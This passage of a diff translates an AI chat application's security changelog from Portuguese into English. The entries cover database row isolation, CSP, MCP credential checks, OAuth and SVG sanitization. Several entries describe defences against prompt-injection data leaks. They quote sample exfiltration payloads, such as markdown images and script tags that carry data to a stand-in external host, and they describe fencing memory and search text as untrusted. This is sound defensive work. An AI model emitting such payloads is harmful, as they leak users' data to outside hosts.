-  caminhos de imagem delas. Uma transação com usuário (toda requisição) nunca ganha esse acesso, e só
-  `server/retention.js` define a flag (teste de lint).
-- **`admin_audit` só aceita inserção** para o papel do app: sem política de update/delete e com
-  `UPDATE, DELETE, TRUNCATE` revogados (`migrate.mjs grants`).
+- **AppKit parser at 64 MB** (`server/appkit.js`, constant `APPKIT_BODY_LIMIT`): it runs before every
+  route and has to admit the largest class (48 MiB); a test prevents any class from exceeding it.
+  Under the AppKit boot this is the per-request memory ceiling; the per-route limits still apply
+  through `Content-Length` (413) and through the 411 on chunked bodies.
+- **CSP in report-only mode and `Permissions-Policy`**: every response carries the target policy in
+  `Content-Security-Policy-Report-Only` (nothing is blocked yet) and
+  `Permissions-Policy: microphone=(self), camera=()`. Violations arrive at `POST /api/csp-report`
+  and become one JSON line per violation, with no query string, sample or identity, capped per user
+  (`CSP_REPORT_PER_MIN`, default 60). The CSP enforced before did not change.
+- **CSRF**: `Sec-Fetch-Site: cross-site` is now always refused with 403 on `/api` writes, even when
+  `Origin` matches the host (`server/csrfGuard.js`).
+- **Message markdown goes through `stripUnsafeMarkdownHtml`** (`shared/markdownSafety.js`), the same filter as documents:
+  response text, question and tool result have raw HTML escaped and `javascript:` links (and other unsafe schemes)
+  replaced with `#` before ReactMarkdown. Block and inline code stay intact (`<div>` stays `<div>`). Defense in depth:
+  ReactMarkdown already does not render raw HTML.
+- **Isolation between users enforced by the database (row-level security, migration 0003)**: the 20
+  app tables in the `ai_prism` schema have `ENABLE` + `FORCE ROW LEVEL SECURITY`. The app connects with
+  a single Postgres role (the service principal, which does not own the tables and does not have `BYPASSRLS`) and
+  every query runs inside `withTx` (`server/db/pool.js`), which sets `app.user_email` and
+  `app.is_admin` only for that transaction; without an identity, no rows (the policies read the
+  identity with `NULLIF(…, '')`, so not even a row with an empty owner is visible or writable without an
+  identity). Per-user tables: only the
+  caller's rows (directly or via `chat_sessions`); DS templates and skills: own or
+  global, and global is only written with the admin flag; admins, MCP catalog, tool policy and
+  model catalog: free to read, write only with the flag. The flag is only turned on by the server
+  after `requireAdmin`/`isAdmin`, never by a header, and does not open other users' own rows. The
+  `WHERE user_email` clauses remain in the queries (defense in depth).
+- **A policy refusal does not downgrade the identity**: an RLS error (42501, "row-level
+  security") is classified as `policy` and surfaces as an error, without falling back to the user's identity
+  and without requesting a grants run.
+- Every search result arrives in a fixed envelope of untrusted external content, with the markers
+  neutralized inside the provider's text. Search logs carry no query, result or provider error. The
+  MCP Service designated for search is still refused on every user connection (shared credential);
+  with the native tool active, user connections to that service or to `system.ai.web_search` are
+  ignored in the turn. Details in `docs/security-threat-model.md` (G12, G14).
+- **MCP: per-user credential also when connecting by name.** Every MCP Service a user
+  connects (from the catalog or typed as `catalogo.schema.servico`) goes through the credential
+  classification in `server/mcpCredentials.js`. A service with a **shared credential** (the same
+  for everyone, e.g. bearer token, OAuth M2M) is **refused** with HTTP 403, code
+  `mcp_shared_credential` and the human-readable reason. The rule fails closed: unreadable metadata or an error
+  in the check also refuse (`mcp_credential_unverified`, `mcp_credential_check_failed`).
+  The check runs on connect, when verifying a saved connection (which is marked as without
+  permission) and in search: the refused by-name candidate appears with the reason and disappears from the tool
+  picker. The MCP Connections list does not open an MCP session (tool cache warm-up) with a
+  refused or no-permission connection. The error never carries the credential; only the class is cached (60 s, per process).
+  Known limit: a connection saved before this rule stays in chat until it is removed (the
+  per-turn check depends on `server/turn.js`, from another task). Documented in
+  `docs/mcp-connections.md` (pt-BR, English and Spanish).
+- **Credential admission on the turn as well.** Every MCP tool offered to the model now comes from a
+  connection that goes through the same rule as connecting (no shared credential, no unverified
+  credential). A connection saved before the rule — or a reference written directly into the session — to an
+  MCP Service with a shared credential offers no tools, in `/api/chat`, `/continue`
+  and `/regenerate`. This includes the MCP Service designated for web search when the native tool
+  is off: it is only used by `web_search` itself, never with the server's full tool list.
+- The turn only reads the admission cache (it never waits for a check): a catalog service with a confirmed
+  class passes straight through; a service connected by name that is not yet verified is left out of that
+  turn and is verified in the background, taking effect from the next turn. The cached class is valid for
+  10 minutes on the turn.
+- **Deck studio input budgets**: saving and AI-editing a deck now reject a presenter note above 9 MiB
+  (UTF-8 bytes, per slide), more than 4 attached images, or an image above 6 MiB decoded (an SVG also counts
+  its raster copy). The response is `413` with `code` and `limit`, before reading the deck or calling a model;
+  previously the extra or oversized image was silently dropped and the note had no cap
+  (`server/routes/decks.js`).
+- **`studioMedia` derived from these caps**: the studio body class drops from 48 MiB to 46 MiB,
+  AI editing at the caps (4 × 6 MiB + a 9 MiB note + 40 full slides = 45.4 MB) plus ~6% of
+  headroom. The native export (25.6 MB at 40 slides) and the AppKit parser (64 MB) do not change.
+  `BODY_LIMIT_STUDIO_MEDIA` remains adjustable.
+- **Keyed hash of the audit trail actor** (`server/audit.js`): the `actor_hash` (and the user
+  target) of `admin_audit` becomes `h2:` + the first 12 hex characters of the HMAC-SHA256 of the
+  lowercased email, keyed with the new secret `APP_AUDIT_HASH_KEY`
+  (`bundle/optional/audit-hash-key-secret.yml.example`, wired by `valueFrom: 'audit-hash-key'` in
+  `app.yaml`). Without the key, the app keeps the previous unsalted sha256 and logs a single warning
+  at boot. The scheme changed on 2026-11-19: rows without the `h2:` prefix belong to the legacy
+  scheme and stay as they are (no migration). The logs' `user_hash` does not change.
+- **First admin grant audited** (`recordBootstrapAdminSeeds`, called by `ensureSchema`): the
+  `bundle/auto_config.py` job seeds the deployer before the app migrates (`admin_audit` does not
+  exist yet on a fresh install), so the app writes the `admins.add` row for that grant right after
+  the migrations (actor `auto-config`, hashed target, workspace host, no email), once per grant.
+- **G8 closed** in the threat model (`docs/security-threat-model.md`, pt-BR and es), with file:line
+  evidence; `docs/fleet-governance.md` (pt-BR and es) no longer says the app has no audit trail of
+  its own and points to `admin_audit`.
+- **Deployer email masked in job output** (`bundle/auto_config.py`): the three lines that printed the
+  initial admin's email in the clear (initial status, seed confirmation, resolved configuration) now
+  show only the masked form `d***@dominio` (`_mask_email`).
+- **New trust boundary: sharing** (`docs/security-threat-model.md`, TB9). Membership is
+  decided in the database (`ai_prism.aip_project_rank`, `aipj_*` policies under RLS): a non-member, including an app
+  admin, reads nothing from a project (404); an empty identity never matches; a **restrictive** policy on
+  `chat_sessions` makes anyone who leaves the project lose its conversations, including the ones they created; a trigger prevents
+  changing a session's owner (`user_email`). No identity is an exception: the retention sweep does not
+  read or delete project conversations (they are outside age-based retention and go away with the project). Proven with raw SQL as the app role in
+  `server/isolation.projects.test.js` and by the permission matrix in `tests/routes/projects.test.mjs`.
+- **Groups fail closed**: the caller's SCIM groups go into each transaction (`app.user_groups`,
+  `withTx`); only a complete SCIM `/Me` 200 counts; 206, a paginated list, a malformed entry, an error, a timeout (3 s) or an unexpected response = no groups, and a group never grants
+  access that could not be proven.
+- **Sensitive topics** (health, politics, religion, personal finance): extraction never stores them (by
+  category and by a word filter in EN/pt-BR/es); a sensitive entry typed by the user only enters the prompt with
+  consent **on that entry** (`sensitiveOptIn`), checked in the read SQL and again before the block is built.
+  Changing the category resets the consent, and a `CHECK` prevents consent on a non-sensitive entry.
+- **No instruction planted in memory:** extraction discards a fact that looks like an instruction to the
+  assistant or that carries a link or address, and the model must mark each fact as `sensitive: false` (without
+  the mark, the fact is dropped). "Esquecer tudo" wins over an in-flight extraction on any instance: it
+  writes `user_memory_state.forgot_at` under the user row's lock, and the extraction's write, under the same
+  lock, writes nothing if a "esquecer tudo" happened after the turn's memory read. Both timestamps always
+  come from the database clock (without the turn's read, extraction reads `clock_timestamp()` before calling the
+  model; the app clock is never used), and the 5 s margin only covers a "esquecer
+  tudo" simultaneous with
+  that read, in favor of forgetting. The memory read during the turn has a 1.5 s timeout and, if it fails, the
+  turn proceeds without the block.
+- **The injected block is treated as data, not instruction:** fixed header marking untrusted content, opening
+  and closing markers, each entry on a single line, with line breaks and markers neutralized. The memory text
+  never goes to the log.
+- **Admin kill-switch:** turning off the `memory` key of the tool policy (`PUT /api/admin/tool-policy/memory`)
+  stops extraction (no model call), injection, and listing (403 `memory_disabled`); deleting remains possible.
+  The check is read in the same query as the entries, with no cache.
+- **Restricted maintenance identity** (migration 0007): the sweep uses a transaction-local
+  `app.maintenance = 'on'`, with no user identity, and the RLS policies give it only the already-expired
+  conversations and their image paths. A transaction with a user (every request) never gets this access, and
+  only `server/retention.js` sets the flag (lint test).
+- **`admin_audit` is insert-only** for the app role: no update/delete policy and with `UPDATE, DELETE, TRUNCATE`
+  revoked (`migrate.mjs grants`).
 - Studio agent sharing: the share request and withdraw audit rows are written by the database from the real state transition (no direct insert), the reviewer of an admin decision is the authenticated admin (not a caller argument), and run steps accept metadata keys only.
-- **O transporte http de loopback do cliente A2A não pode ser ligado em produção (agentes, T10).** `A2A_ALLOW_INSECURE_LOCAL=1` só vale
-  fora de `NODE_ENV=production` e fora do runtime de Apps; e um Agent Card com mais de 16 interfaces é recusado inteiro, em vez de
-  validar só as primeiras.
+- **The A2A client's loopback http transport cannot be turned on in production (agents, T10).** `A2A_ALLOW_INSECURE_LOCAL=1` only applies
+  outside `NODE_ENV=production` and outside the Apps runtime; and an Agent Card with more than 16 interfaces is rejected whole, instead of
+  validating only the first ones.
 
-- **Ids de tarefa e contexto do agente remoto são tratados como identificadores opacos (agentes, T10).** Um id fora do formato
-  seguro (até 128 caracteres de `A-Za-z0-9._:~-`) ou que carregue a credencial do app, ou algo com formato de token, é descartado:
-  nunca é gravado nem devolvido. O `GRANT` mostrado ao administrador agora cita os identificadores com crases, então catálogos e
-  esquemas com hífen geram um comando válido.
+- **Task and context ids from the remote agent are treated as opaque identifiers (agents, T10).** An id outside the safe
+  format (up to 128 characters of `A-Za-z0-9._:~-`) or that carries the app's credential, or something shaped like a token, is discarded:
+  it is never stored or returned. The `GRANT` shown to the administrator now quotes identifiers with backticks, so catalogs and
+  schemas with a hyphen produce a valid command.
 
-- **Todo identificador que o agente remoto devolve passa por um único filtro (agentes, T10).** Ids de tarefa e de contexto são aceitos
-  só por um ponto de entrada: se um id é inseguro (formato, tamanho, a credencial ou algo com formato de token), os dois ids são
-  descartados pelo resto da chamada, inclusive ao parar (Stop) e no corpo do `CancelTask`, e a conversa guardada daquele chat e
-  agente é apagada, para a próxima mensagem começar do zero em vez de reaproveitar um contexto antigo.
-- **Fluxo OAuth com PKCE (S256) e `state` selado (agentes, T11).** O `state` leva o verificador e o e-mail cifrados (AES-256-GCM) e
-  vale uma vez, por até 10 minutos, **em todas as réplicas**: o uso é registrado por uma única instrução atômica numa tabela do
-  Postgres (`a2a_oauth_states`, só o hash do nonce e a validade; as linhas vencidas são apagadas a cada uso). Só é aceito para a
-  mesma pessoa e o mesmo navegador (cookie `HttpOnly`, `SameSite=Lax`, restrito ao caminho do fluxo), e um retorno que não prova
-  ser dela (inclusive o `?error=` do provedor) nunca apaga o cookie de um fluxo em andamento. Uma tentativa recusada não chega ao provedor. O redirecionamento volta sempre para um caminho fixo do próprio
-  app, só com o id do provedor e um código de um conjunto fixo: nunca token, código ou texto do provedor.
-- **O token da pessoa só vai aos endereços do provedor (agentes, T11).** O token OAuth é enviado apenas a hosts que casam com os
-  `hostPatterns` do provedor, em https, e um token do Databricks nunca é usado como alternativa. Os tokens ficam cifrados
-  (`user_oauth_tokens`, só a própria pessoa lê), são renovados antes de vencer (uma renovação só para chamadas simultâneas) e uma
-  renovação recusada pelo provedor desconecta a pessoa apagando **só a versão que ela renovou** (comparar-e-apagar numa instrução):
-  uma credencial mais nova salva por outra réplica nunca é apagada. Uma falha passageira mantém a conexão.
+- **Every identifier the remote agent returns goes through a single filter (agents, T10).** Task and context ids are accepted
+  through only one entry point: if an id is unsafe (format, length, the credential or something shaped like a token), both ids are
+  discarded for the rest of the call, including on stop (Stop) and in the `CancelTask` body, and the stored conversation for that chat and
+  agent is erased, so the next message starts from scratch instead of reusing an old context.
+- **OAuth flow with PKCE (S256) and a sealed `state` (agents, T11).** The `state` carries the verifier and the email encrypted
+  (AES-256-GCM) and is valid once, for up to 10 minutes, **across all replicas**: its use is recorded by a single atomic statement
+  in a Postgres table (`a2a_oauth_states`, only the nonce hash and the expiry; expired rows are deleted on each use). It is only
+  accepted for the same person and the same browser (`HttpOnly`, `SameSite=Lax` cookie, restricted to the flow's path), and a
+  return that does not prove it is theirs (including the provider's `?error=`) never deletes the cookie of a flow in progress. A
+  rejected attempt does not reach the provider. The redirect always goes back to a fixed path of the app itself, with only the
+  provider id and a code from a fixed set: never a token, code or provider text.
+- **The person's token only goes to the provider's addresses (agents, T11).** The OAuth token is sent only to hosts that match the
+  provider's `hostPatterns`, over https, and a Databricks token is never used as a fallback. Tokens are stored encrypted
+  (`user_oauth_tokens`, readable only by the person themselves), are renewed before they expire (a single renewal for concurrent
+  calls), and a renewal refused by the provider disconnects the person by deleting **only the version they renewed**
+  (compare-and-delete in one statement): a newer credential saved by another replica is never deleted. A transient failure keeps
+  the connection.
 - OAuth tokens for external agents are stored only as AES-256-GCM ciphertext bound to their row, with the key taken from the `A2A_TOKEN_ENC_KEY` app secret; the column refuses anything that is not that envelope, and no error message carries a token or the key.
-- **Hardening do branding white-label após o #286.** Nenhuma URL com credencial sai da camada de busca rumo ao prompt do modelo, à resposta da API de extração ou ao armazenamento (`app_settings`, `admin_audit`, `GET /api/branding`), seja qual for o campo: a limpeza roda uma vez em cada saída (prompt, resposta, gravação) e remove usuário, parâmetros `;`, query e fragmento de qualquer URL, inclusive as embutidas em CSS, rótulos, notas, SVG e no texto que o modelo devolve (ou codificadas em %, entidades HTML, escapes CSS e escapes \\u/\\x do JSON/JavaScript); pedaços de query soltos (`?chave=valor`, `#chave=valor`, `&chave=valor`, ou `chave=valor` com nome de credencial) também são removidos, mesmo sem URL em volta. A URL de origem guarda só esquema, host e caminho. Todo texto produzido pelo modelo passa pelo limpador de textos antes de entrar no branding. O texto de marca devolvido pelo agente (nome, títulos, subtítulo, rodapé, justificativa) não carrega links; o texto que o admin digita não muda.
-- **SVG de logo agora é analisado e filtrado por lista de permissão no servidor** (sanitize-html, em modo XML com maiúsculas preservadas), e um portão compartilhado só de rejeição (também usado no navegador) recusa qualquer SVG com referência externa, `href` que não seja `#id` ou imagem raster em base64, `url()` fora do documento, script, manipulador de evento, entidade ou `@import`. Um SVG que o portão recusa perde o logo em vez de vazar. Logos já salvos são limpos de novo na leitura.
-- O texto extraído do site vai ao modelo cercado como dado não confiável, e as rotas de extração por URL e por pasta usam o limite de chamadas ao modelo (turnos), não só o limite geral da API.
-- **`GET /api/geo/:file` não segue links simbólicos nem sai da pasta de dados.** Um nome listado no manifesto que seja um
-  link simbólico, que resolva para fora de `shared/geo/data` ou que não seja um arquivo comum responde 404, e o tamanho é
-  conferido antes de ler qualquer byte (teto de 2 MiB por arquivo; no máximo 8 MiB em memória, descartando o menos usado).
-- **O servidor valida o modelo de imagem contra o catálogo habilitado.** Um modelo de imagem que o admin desabilitou não pode mais ser chamado: o turno (chat, continuar e regenerar) resolve o modelo entre os habilitados (escolha do cliente, seleção salva, padrão da organização, primeiro habilitado) e, sem nenhum, não oferece a tool `generate_image`; um modelo de imagem indicado pelo cliente que não está mais habilitado (seletor desatualizado) é substituído pelo fallback e a resposta avisa em uma linha ("O modelo de imagem X não está mais disponível; usei Y."; X só aparece se for um modelo do catálogo, nenhum texto da requisição entra na resposta salva); a tool não cai mais num padrão desabilitado, e `PUT /api/image-models/selected` responde 400 para um id fora do conjunto habilitado. Nova chave `IMAGE_GENERATION=off` desliga a geração de imagem (sem a tool e com `GET /api/image-models` vazio). Desabilitar todos os modelos de imagem desliga a geração (sem fallback para o padrão curado; a aba Modelos avisa), e uma falha ao ler o catálogo não oferece a tool naquele turno. Ideia de jcsn13.
-- **Base da política de saída de URLs (fundação da correção de vazamento por imagem/link, T1).** Novo módulo
-  compartilhado `shared/urlEgressPolicy` (cliente e servidor): valida a lista de origens permitidas
-  (`EXTERNAL_ASSET_ORIGINS` e a lista do admin; só `https`, sem curinga, IP, caminho, credenciais, no máximo 32,
-  nunca os hosts do app, do workspace ou da Databricks), classifica o `src` de uma imagem com o parser de URL do
-  navegador (sufixo, subdomínio, userinfo, porta, ponto final, `%2e`, protocolo relativo, `file:` e `ftp:` ficam
-  bloqueados) e lista os hosts externos de um markdown ou HTML. Novo `logEgress` (`server/egressLog.ts`) grava
-  `egress_blocked` com apenas o host (nunca caminho nem query), com limite por usuário (`EGRESS_LOG_PER_MIN`,
-  padrão 60). Nenhuma mudança de comportamento ainda: as próximas tarefas ligam a política.
-- **O log de saída bloqueada passa a nomear todos os hosts (md-exfil T10).** O extrator de hosts de `url()` e `@import`
-  agora usa um tokenizador CSS de verdade (strings, escapes, comentários e bad-url conforme a especificação), então aspas
-  ou espaços escapados dentro de `url()` não escondem mais o host. Os hosts citados em handlers `on*` removidos são lidos
-  com `new URL()`, cobrindo userinfo, barras escapadas e hosts de um só rótulo. Só telemetria: a saída do sanitizador e a
-  aplicação (CSP e sanitizadores) não mudam; o trabalho é linear e continua limitado pelo mesmo teto de tamanho.
+- **White-label branding hardening after #286.** No URL with credentials leaves the fetch layer toward the model prompt, the extraction API response, or storage (`app_settings`, `admin_audit`, `GET /api/branding`), whatever the field: the cleanup runs once on each output (prompt, response, write) and removes user, `;` parameters, query, and fragment from any URL, including those embedded in CSS, labels, notes, SVG, and in the text the model returns (or encoded as %, HTML entities, CSS escapes, and JSON/JavaScript \\u/\\x escapes); loose query pieces (`?chave=valor`, `#chave=valor`, `&chave=valor`, or `chave=valor` with a credential name) are also removed, even without a surrounding URL. The source URL keeps only scheme, host, and path. All model-produced text goes through the text sanitizer before entering the branding. The brand text returned by the agent (name, titles, subtitle, footer, justification) carries no links; text the admin types does not change.
+- **Logo SVG is now parsed and filtered by allowlist on the server** (sanitize-html, in XML mode with case preserved), and a shared reject-only gate (also used in the browser) refuses any SVG with an external reference, an `href` that is not `#id` or a base64 raster image, a `url()` outside the document, script, event handler, entity, or `@import`. An SVG the gate refuses loses the logo instead of leaking. Logos already saved are cleaned again on read.
+- Text extracted from the site goes to the model fenced as untrusted data, and the extraction routes by URL and by folder use the model-call (turn) limit, not just the general API limit.
+- **`GET /api/geo/:file` does not follow symbolic links or leave the data folder.** A name listed in the manifest that is a
+  symbolic link, that resolves outside `shared/geo/data` or that is not a regular file answers 404, and the size is
+  checked before reading any byte (2 MiB cap per file; at most 8 MiB in memory, evicting the least recently used).
+- **The server validates the image model against the enabled catalog.** An image model that the admin disabled can no longer be called: the turn (chat, continue and regenerate) resolves the model among the enabled ones (client choice, saved selection, organization default, first enabled) and, with none, does not offer the `generate_image` tool; an image model indicated by the client that is no longer enabled (stale picker) is replaced by the fallback and the response says so in one line ("O modelo de imagem X não está mais disponível; usei Y."; X only appears if it is a catalog model, no request text enters the saved response); the tool no longer falls back to a disabled default, and `PUT /api/image-models/selected` responds 400 for an id outside the enabled set. New key `IMAGE_GENERATION=off` turns image generation off (no tool and with an empty `GET /api/image-models`). Disabling all image models turns generation off (no fallback to the curated default; the Models tab warns), and a failure to read the catalog does not offer the tool on that turn. Idea from jcsn13.
+- **Foundation of the URL egress policy (base of the image/link leak fix, T1).** New shared
+  module `shared/urlEgressPolicy` (client and server): validates the allowed-origins list
+  (`EXTERNAL_ASSET_ORIGINS` and the admin's list; `https` only, no wildcard, IP, path, credentials, at most 32,
+  never the app's, workspace's or Databricks's hosts), classifies an image's `src` with the browser's URL parser
+  (suffix, subdomain, userinfo, port, trailing dot, `%2e`, protocol-relative, `file:` and `ftp:` are
+  blocked) and lists the external hosts of a markdown or HTML. New `logEgress` (`server/egressLog.ts`) records
+  `egress_blocked` with only the host (never path or query), with a per-user limit (`EGRESS_LOG_PER_MIN`,
+  default 60). No behavior change yet: the next tasks wire up the policy.
+- **The blocked-output log now names every host (md-exfil T10).** The host extractor for `url()` and `@import`
+  now uses a real CSS tokenizer (strings, escapes, comments and bad-url per the specification), so escaped quotes
+  or spaces inside `url()` no longer hide the host. Hosts cited in removed `on*` handlers are read
+  with `new URL()`, covering userinfo, escaped slashes and single-label hosts. Telemetry only: the sanitizer output and the
+  enforcement (CSP and sanitizers) do not change; the work is linear and remains bounded by the same size ceiling.
 
-  Também passam a ser registrados os hosts de strings dentro de `image-set()`/`-webkit-image-set()` e de URLs de handler
-  sem esquema com porta, caminho ou `localhost` (`//localhost:43143/p.png`); um comentário dentro de `url()` sem aspas
-  deixa de gerar host falso. Quando um limite de trabalho é atingido (256 candidatos ou 2.048 caracteres por URL), a
-  entrada do log traz `truncated: true`, indicando que podem faltar hosts.
-- **A CSP aplicada passa a bloquear scripts remotos (md-exfil T11, ADR-9).** O cabeçalho agora inclui
-  `default-src 'self'` e `script-src 'self' 'unsafe-inline'`. Um script de um card de design system, ou de um slide que
-  passasse pelo sanitizador, não consegue mais carregar `<script src=https://host/x.js?d=<dados>>`: o carregamento é
-  bloqueado e reportado (`csp_violation`), e o script inline do editor de slides e dos design systems segue funcionando.
-  As duas diretivas nunca recebem origens da lista permitida, `blob:`, `'unsafe-eval'` nem `*`.
+  Hosts from strings inside `image-set()`/`-webkit-image-set()` and from scheme-less handler URLs with a port,
+  path or `localhost` (`//localhost:43143/p.png`) are now also logged; a comment inside an unquoted `url()`
+  no longer produces a false host. When a work limit is reached (256 candidates or 2,048 characters per URL), the
+  log entry carries `truncated: true`, indicating that hosts may be missing.
+- **The enforced CSP now blocks remote scripts (md-exfil T11, ADR-9).** The header now includes
+  `default-src 'self'` and `script-src 'self' 'unsafe-inline'`. A script from a design system card, or from a slide that
+  got through the sanitizer, can no longer load `<script src=https://host/x.js?d=<dados>>`: the load is
+  blocked and reported (`csp_violation`), and the inline script of the slide editor and design systems keeps working.
+  The two directives never receive origins from the allowed list, `blob:`, `'unsafe-eval'` or `*`.
 
-  **Atenção:** um design system que carregue uma biblioteca de um CDN deixa de funcionar; é preciso embutir a biblioteca
-  no zip. `CSP_EGRESS=report` no `app.yaml` (com novo deploy do mesmo build) remove essas duas diretivas junto com as de
-  egress. A navegação de um frame com sandbox para um host externo é
-  bloqueada pelo `frame-src`; continua aberto, enquanto houver script inline num frame com sandbox, o WebRTC (pacote STUN
-  para um host externo); fechá-lo exige servir esses frames de uma origem própria. O MCP App deixa de gerar o relatório
-  de `eval` do zod (`jitless`).
-- **Um SVG armazenado não executa mais script quando aberto como página (md-exfil T12).** `GET /api/images/:id` devolvia o
-  tipo de conteúdo guardado, então um SVG aberto em navegação de nível superior (ou em outra aba) rodava o `<script>` na
-  origem do app, com a sessão do usuário. Agora toda rota que devolve bytes guardados ou gerados (a imagem e as
-  exportações `.pptx`, `.docx`, `.md` e `.xlsx`) envia `Content-Security-Policy: default-src 'none'; img-src 'self' data:;
-  style-src 'unsafe-inline'; sandbox`, `X-Content-Type-Options: nosniff` e `Content-Disposition: attachment` para tudo que
-  não seja imagem raster (PNG, JPEG, GIF, WebP, AVIF, BMP). Uma imagem raster continua inline, porque o app a carrega
-  como `<img>`, que nunca executa script de SVG. O tipo de conteúdo continua correto e os downloads mantêm o nome.
-  Um único auxiliar (`server/artifactHeaders.ts`) é aplicado por rota; o shell do app e os frames de MCP Apps
-  (`buildViewCsp`) não mudam.
-- **CSP de saída aplicada por padrão (correção do vazamento de dados por imagem/link sem clique, T2).** O cabeçalho
-  `Content-Security-Policy` do app agora inclui `img-src`, `font-src`, `style-src`, `media-src`, `connect-src` e
-  `frame-src`, além de `report-uri`/`report-to`: o navegador só carrega recursos do próprio app (mais `data:` e `blob:`),
-  então `![x](https://servidor-externo/?d=<dados>)` escrito pelo modelo ou por uma ferramenta não faz mais a requisição.
-  Os iframes de slides, documentos e previews herdam a mesma política. Violações bloqueadas chegam ao log
-  `csp_violation` (disposição `enforce`).
-- **Origens externas permitidas, sem redeploy.** Um admin lista origens `https` em `app_settings.external_asset_origins`
-  (`GET`/`PUT /api/admin/egress/settings`, auditado como `egress.settings`; vale em até 15 s em todas as réplicas), e
-  `EXTERNAL_ASSET_ORIGINS` no `app.yaml` define um piso. Elas abrem só imagens, fontes e estilos, nunca `connect-src`,
-  `media-src` nem `frame-src`. O cabeçalho nunca espera o banco: usa o valor em cache (ou o piso do ambiente) e mantém o
-  último valor bom se a leitura falhar. `/api/me` devolve `externalAssetOrigins`.
-- **Como reverter.** `CSP_EGRESS=report` no `app.yaml` (mesmo build, novo deploy) tira as diretivas de saída do cabeçalho
-  aplicado; só o Report-Only observa. Um design system que dependa de fonte ou imagem remota deve ter a origem liberada por
-  um admin. O `client/dist` será reconstruído na release 2.0.0 (o link do Google Fonts no `index.html` publicado seria
-  bloqueado por `style-src`/`font-src`).
-- **Revisão de QA (T2).** Só o texto exato `report` em `CSP_EGRESS` desliga a CSP de saída (`REPORT`, ` Report ` ou
-  erros de digitação continuam aplicando), com um aviso no boot quando o valor é outro. Os logs `csp_violation` não
-  trazem mais o caminho da página (só `about:srcdoc`/`about:blank`), apenas a diretiva, a origem bloqueada e a disposição.
-- **Cartão de administração das origens externas de recursos (md-exfil T3).** A aba Administradores ganhou o
-  cartão "Origens externas de recursos": o administrador adiciona, remove e salva as origens `https` de onde
-  imagens, fontes e folhas de estilo podem carregar. Cada entrada é validada no cliente com as mesmas regras do
-  servidor (sem curinga, `http`, caminho, IP ou hosts da plataforma) e as origens que o servidor recusar são
-  listadas. O cartão mostra, somente leitura, o piso definido por `EXTERNAL_ASSET_ORIGINS` e o modo atual
-  (`enforce` ou `report`), e avisa que uma origem permitida pode receber o que o modelo escrever em uma URL de
-  imagem, que a mudança chega à política em cerca de 15 s e vale só para páginas carregadas depois, e que a origem
-  libera apenas imagens, fontes e folhas de estilo. Quem não é administrador não vê o cartão. Textos em pt-BR, en e es.
-- **Imagens externas não carregam mais no chat, nos documentos e no README do design system (T4).** Uma imagem
-  em markdown (`![](https://host/?dado=...)`) gerada pelo modelo ou vinda de uma ferramenta era buscada pelo
-  navegador sem nenhum clique, o que vazava o conteúdo da URL. Agora toda imagem cuja origem não é do próprio app
-  (nem `data:` de imagem, nem uma origem liberada pelo admin) vira um espaço reservado nomeado, "Imagem não
+  **Note:** a design system that loads a library from a CDN stops working; the library must be embedded
+  in the zip. `CSP_EGRESS=report` in `app.yaml` (with a new deploy of the same build) removes these two directives along with the
+  egress ones. Navigation of a sandboxed frame to an external host is
+  blocked by `frame-src`; still open, as long as there is an inline script in a sandboxed frame, is WebRTC (STUN packet
+  to an external host); closing it requires serving those frames from their own origin. The MCP App no longer generates the
+  zod `eval` report (`jitless`).
+- **A stored SVG no longer runs script when opened as a page (md-exfil T12).** `GET /api/images/:id` returned the stored
+  content type, so an SVG opened in top-level navigation (or in another tab) ran the `<script>` in the
+  app's origin, with the user's session. Now every route that returns stored or generated bytes (the image and the
+  `.pptx`, `.docx`, `.md` and `.xlsx` exports) sends `Content-Security-Policy: default-src 'none'; img-src 'self' data:;
+  style-src 'unsafe-inline'; sandbox`, `X-Content-Type-Options: nosniff` and `Content-Disposition: attachment` for everything that
+  is not a raster image (PNG, JPEG, GIF, WebP, AVIF, BMP). A raster image stays inline, because the app loads it
+  as `<img>`, which never runs SVG script. The content type stays correct and downloads keep their name.
+  A single helper (`server/artifactHeaders.ts`) is applied per route; the app shell and the MCP Apps frames
+  (`buildViewCsp`) do not change.
+- **Egress CSP enforced by default (fix for the click-free data leak through image/link, T2).** The app's
+  `Content-Security-Policy` header now includes `img-src`, `font-src`, `style-src`, `media-src`, `connect-src` and
+  `frame-src`, besides `report-uri`/`report-to`: the browser only loads resources from the app itself (plus `data:` and `blob:`),
+  so `![x](https://servidor-externo/?d=<dados>)` written by the model or by a tool no longer makes the request.
+  The iframes of slides, documents and previews inherit the same policy. Blocked violations reach the
+  `csp_violation` log (disposition `enforce`).
+- **External origins allowed, without a redeploy.** An admin lists `https` origins in `app_settings.external_asset_origins`
+  (`GET`/`PUT /api/admin/egress/settings`, audited as `egress.settings`; takes effect within 15 s on all replicas), and
+  `EXTERNAL_ASSET_ORIGINS` in `app.yaml` sets a floor. They open only images, fonts and styles, never `connect-src`,
+  `media-src` or `frame-src`. The header never waits for the database: it uses the cached value (or the environment floor) and keeps the
+  last good value if the read fails. `/api/me` returns `externalAssetOrigins`.
+- **How to roll back.** `CSP_EGRESS=report` in `app.yaml` (same build, new deploy) removes the egress directives from the
+  applied header; only Report-Only observes. A design system that depends on a remote font or image must have the origin allowed by
+  an admin. `client/dist` will be rebuilt in release 2.0.0 (the Google Fonts link in the published `index.html` would be
+  blocked by `style-src`/`font-src`).
+- **QA review (T2).** Only the exact text `report` in `CSP_EGRESS` turns the egress CSP off (`REPORT`, ` Report ` or
+  typos keep enforcing), with a warning at boot when the value is anything else. The `csp_violation` logs no longer
+  carry the page path (only `about:srcdoc`/`about:blank`), just the directive, the blocked origin and the disposition.
+- **Admin card for external asset origins (md-exfil T3).** The Administrators tab gained the
+  "Origens externas de recursos" card: the administrator adds, removes, and saves the `https` origins images, fonts, and
+  stylesheets may load from. Each entry is validated on the client with the same rules as the
+  server (no wildcard, `http`, path, IP, or platform hosts) and the origins the server refuses are
+  listed. The card shows, read-only, the floor set by `EXTERNAL_ASSET_ORIGINS` and the current mode
+  (`enforce` or `report`), and warns that an allowed origin may receive what the model writes into an image
+  URL, that the change reaches the policy in about 15 s and only applies to pages loaded afterward, and that the origin
+  allows only images, fonts, and stylesheets. Non-administrators do not see the card. Text in pt-BR, en, and es.
+- **External images no longer load in chat, documents and the design system README (T4).** A markdown image
+  (`![](https://host/?dado=...)`) generated by the model or coming from a tool was fetched by the
+  browser without any click, which leaked the URL's content. Now every image whose origin is not the app itself
+  (nor an image `data:`, nor an origin allowed by the admin) becomes a named placeholder, "Imagem não
   carregada: texto alternativo (host)", que mostra o host e nunca é uma `<img>`, sem opção de "carregar mesmo
